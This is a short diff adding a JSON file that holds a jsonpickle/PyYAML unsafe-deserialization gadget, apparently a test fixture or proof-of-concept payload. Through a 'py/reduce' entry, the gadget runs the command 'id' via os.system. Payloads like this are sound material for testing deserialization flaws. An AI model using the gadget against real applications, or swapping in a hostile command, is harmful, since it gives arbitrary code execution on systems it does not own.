@@ -1,0 +1,5 @@
+{
+  "py/object": "subprocess.Popen",
+  "py/reduce": [{"py/type": "os.system"}, ["id"]],
+  "_comment": "jsonpickle/pyyaml-unsafe object-reconstruction reduce gadget."
+}
